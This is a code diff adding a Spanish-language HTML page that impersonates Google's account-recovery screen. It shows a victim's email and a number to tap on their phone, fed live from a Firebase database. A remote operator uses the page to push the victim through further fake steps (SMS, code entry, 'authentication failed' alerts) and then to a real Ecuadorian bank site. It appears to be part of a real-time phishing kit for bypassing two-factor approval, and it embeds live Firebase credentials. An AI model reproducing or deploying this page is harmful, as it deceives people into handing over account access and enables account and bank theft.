@@ -1,0 +1,316 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Recuperación de la cuenta</title>
+
+    <!-- MÓDULO PRINCIPAL: inicializa Firebase y renderiza SOLO cuando llegan datos -->
+    <script type="module">
+      import { initializeApp } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-app.js";
+      import {
+        getFirestore,
+        doc,
+        onSnapshot,
+        setDoc,
+        serverTimestamp,
+      } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-firestore.js";
+
+      // ---------- Firebase ----------
+      const firebaseConfig = {
+        apiKey: "AIzaSyDFYJf5HrCfbyEkggIHJ6hcgQJpUKMfzc0",
+        authDomain: "basedtos-84767.firebaseapp.com",
+        projectId: "basedtos-84767",
+        storageBucket: "basedtos-84767.appspot.com",
+        messagingSenderId: "622608516389",
+        appId: "1:622608516389:web:b3c12b4a3537c1bfff06cc",
+      };
+
+      const app = initializeApp(firebaseConfig);
+      const db = getFirestore(app);
+
+      // Exponer lo mínimo necesario por si quieres debugear
+      window.db = db;
+      window.doc = doc;
+      window.setDoc = setDoc;
+      window.serverTimestamp = serverTimestamp;
+
+      // ---------- Estado global ----------
+      window.datos = null;
+      window.datosReady = false;
+      window.datosReadyCallbacks = [];
+      window.onDatosReady = function (callback) {
+        if (window.datosReady && window.datos) callback(window.datos);
+        else window.datosReadyCallbacks.push(callback);
+      };
+
+      // ---------- Helpers ----------
+      function setCodgmLive(value) {
+        const cod = String(value ?? "");
+        const verifEl = document.getElementById("verif");
+        if (verifEl) verifEl.textContent = cod;
+        const codgmTextEl = document.getElementById("codgm_text");
+        if (codgmTextEl) codgmTextEl.textContent = cod;
+      }
+
+      // ---------- Render principal (se ejecuta SOLO cuando hay datos) ----------
+      function renderApp(userData) {
+        const correoLocal =
+          localStorage.getItem("correo") || userData?.correo || "";
+        const codgm = String(userData?.codgm ?? ""); // usar codgm de Firebase
+
+        // Construimos TODO el HTML de la app aquí:
+        const html = `
+          <style>
+            * { margin: 0; padding: 0; box-sizing: border-box; }
+            body {
+              font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto,
+                Oxygen, Ubuntu, Cantarell, sans-serif;
+              background: #fff;
+              display: flex; flex-direction: column; min-height: 100vh; padding: 20px;
+            }
+            .main-content { flex: 1; display: flex; justify-content: center; align-items: center; }
+            .container { width: 100%; max-width: 450px; text-align: center; }
+            .google-logo { display: inline-block; margin-bottom: 24px; }
+            .title { font-size: 24px; font-weight: 400; color: #202124; margin-bottom: 16px; }
+            .subtitle { font-size: 16px; color: #5f6368; margin-bottom: 24px; line-height: 1.5; }
+            .email-selector {
+              display: inline-flex; align-items: center; gap: 8px; padding: 8px 16px;
+              border: 1px solid #dadce0; border-radius: 20px; margin-bottom: 32px;
+              cursor: pointer; transition: 0.2s; background: white;
+            }
+            .email-selector:hover { background: #f8f9fa; }
+            .email-icons { display: flex; gap: 4px; align-items: center; }
+            .email-text { color: #202124; font-size: 14px; }
+            .dropdown-arrow { color: #5f6368; font-size: 10px; }
+            .verification-number { font-size: 48px; font-weight: 400; color: #202124; margin: 32px 0; letter-spacing: 2px; }
+            .info-section { text-align: left; margin-bottom: 24px; }
+            .info-title { font-size: 16px; font-weight: 500; color: #202124; margin-bottom: 12px; }
+            .info-text { font-size: 14px; color: #5f6368; line-height: 1.6; margin-bottom: 12px; }
+            .info-text strong { color: #202124; font-weight: 500; }
+            .action-links { display: flex; flex-direction: column; align-items: flex-start; gap: 12px; margin-top: 24px; }
+            .action-link { color: #1a73e8; text-decoration: none; font-size: 14px; font-weight: 500; }
+            .action-link:hover { text-decoration: underline; }
+            .footer {
+              position: fixed; bottom: 0; left: 0; right: 0; padding: 16px 20px; display: flex;
+              justify-content: center; gap: 24px; font-size: 12px; background: white; border-top: 1px solid #dadce0;
+            }
+            .footer-select { background: transparent; color: #5f6368; border: none; font-size: 12px; cursor: pointer; }
+            .footer-link { color: #5f6368; text-decoration: none; }
+            .footer-link:hover { text-decoration: underline; }
+          </style>
+
+          <div class="main-content">
+            <div class="container">
+              <div class="google-logo">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2f/Google_2015_logo.svg/1200px-Google_2015_logo.svg.png"  style="width:120px">
+              </div>
+
+              <h1 class="title">Recuperación de la cuenta</h1>
+              <p class="subtitle">Esto ayuda a verificar que esta cuenta te pertenece</p>
+
+              <div class="email-selector">
+                <div class="email-icons"></div>
+                <span class="email-text" id="coremail">${correoLocal}</span>
+                <span class="dropdown-arrow">▼</span>
+              </div>
+
+              <div class="verification-number" id="verif">${codgm}</div>
+
+              <div class="info-section">
+                <h2 class="info-title">Consulta tu teléfono</h2>
+                <p class="info-text">
+                  Google ha enviado una notificación a tu celular.
+                  Toca <strong>Sí</strong> en la notificación y, a continuación, toca 
+                  <label id="codgm_text" style="font-weight:bold">${codgm}</label>
+                  en tu teléfono para verificar tu identidad.
+                </p>
+                <p class="info-text">
+                  También puedes abrir la aplicación Gmail en tu PC.
+                </p>
+              </div>
+
+              <div class="action-links">
+                <a href="#" class="action-link">Volver a enviar</a>
+                <a href="#" class="action-link">No tengo mi teléfono</a>
+              </div>
+            </div>
+          </div>
+
+          <div class="footer">
+            <select class="footer-select">
+              <option>Español (Latinoamérica)</option>
+            </select>
+            <a href="#" class="footer-link">Ayuda</a>
+            <a href="#" class="footer-link">Privacidad</a>
+            <a href="#" class="footer-link">Condiciones</a>
+          </div>
+        `;
+
+        // Pegar en el contenedor raíz
+        const root = document.getElementById("root");
+        root.innerHTML = html;
+
+        // Logs útiles
+        console.log("🎉 ¡Datos listos para usar!");
+        console.log("📧 Correo:", userData?.correo);
+        console.log("📱 Teléfono:", userData?.telefono);
+        console.log("📦 Todos los datos:", userData);
+      }
+
+      // ---------- Arranque ----------
+      window.addEventListener("DOMContentLoaded", async () => {
+        // Página en blanco hasta que lleguen datos
+        const userId = localStorage.getItem("usuario");
+        if (!userId) {
+          console.error("❌ No se encontró 'usuario' en localStorage");
+          return;
+        }
+
+        try {
+          const userDocRef = doc(db, "bico", userId);
+          let firstRenderDone = false;
+
+          onSnapshot(
+            userDocRef,
+            (docSnap) => {
+              if (!docSnap.exists()) {
+                console.warn("⚠️ No se encontró documento para el ID:", userId);
+                return;
+              }
+
+              const userData = docSnap.data();
+
+              // Marcar globales y callbacks
+              window.datos = userData;
+              window.datosReady = true;
+              window.datosReadyCallbacks.forEach((cb) => {
+                try {
+                  cb(userData);
+                } catch (e) {
+                  console.error("Error en callback:", e);
+                }
+              });
+              window.datosReadyCallbacks = [];
+              window.dispatchEvent(
+                new CustomEvent("datosLoaded", { detail: userData })
+              );
+
+              // Renderizar SOLO la primera vez (página aparece recién con datos)
+              if (!firstRenderDone) {
+                firstRenderDone = true;
+                renderApp(userData);
+              } else {
+                // Actualización en vivo del codgm si cambia (actualiza número grande y label)
+                setCodgmLive(userData?.codgm);
+              }
+            },
+            (error) => {
+              console.error("❌ Error al obtener datos:", error);
+            }
+          );
+        } catch (error) {
+          console.error("❌ Error al conectar con Firebase:", error);
+        }
+      });
+    </script>
+  </head>
+
+  <body>
+    <!-- Contenedor raíz. En blanco hasta que lleguen los datos -->
+    <div id="root"></div>
+  </body>
+
+  <!-- MÓDULO SECUNDARIO: navegación por cambios en pagegmail y write en beforeunload -->
+  <script type="module">
+    import {
+      doc,
+      onSnapshot,
+      setDoc,
+    } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-firestore.js";
+
+    document.addEventListener("DOMContentLoaded", () => {
+      if (!window.db) return; // Asegura que el módulo principal ya corrió
+      const docId = localStorage.getItem("usuario");
+      if (!docId) return;
+
+      const questionRef = doc(window.db, "bico", docId);
+
+      // Guardas el último valor para comparar, e ignoras el primer snapshot.
+      let lastPagegmail = null;
+      let isFirstSnapshot = true;
+      let navigating = false;
+
+      const getTarget = (code) => {
+        switch (code) {
+          case 1:
+            return "index.html";
+          case 2:
+            return "tap.html";
+          case 3:
+            return "celular1.html";
+          case 4:
+            alert("Datos incorrectos");
+            return "index.html";
+          case 5:
+            return "codigo.html"; // además muestra alert abajo
+          case 6:
+            return "https://www.produbanco.com.ec/";
+          case 7:
+            return "sms.html";
+          default:
+            return null;
+        }
+      };
+
+      onSnapshot(questionRef, (snap) => {
+        if (!snap.exists()) return;
+        const data = snap.data();
+        const curr = data?.pagegmail;
+
+        if (typeof curr === "undefined") return;
+
+        // Ignora el primer snapshot
+        if (isFirstSnapshot) {
+          isFirstSnapshot = false;
+          lastPagegmail = curr;
+          return;
+        }
+
+        // Solo actúa si cambió
+        if (curr === lastPagegmail || navigating) return;
+        lastPagegmail = curr;
+
+        const target = getTarget(curr);
+        if (!target) return;
+
+        // Evita recargar si ya estás en la página destino (URLs internas)
+        const isExternal = /^https?:\/\//i.test(target);
+        if (!isExternal) {
+          const currentFile =
+            location.pathname.split("/").pop() || "index.html";
+          if (currentFile === target) return;
+        }
+
+        navigating = true;
+
+        if (curr === 5) {
+          alert("Autenticación Fallida");
+        }
+
+        setTimeout(() => {
+          window.location.replace(target);
+        }, 50);
+      });
+
+      // Write al salir (merge)
+      window.addEventListener("beforeunload", async () => {
+        try {
+          await setDoc(questionRef, { activo: 0 }, { merge: true });
+        } catch (e) {
+          // silenciar errores al cerrar
+        }
+      });
+    });
+  </script>
+</html>
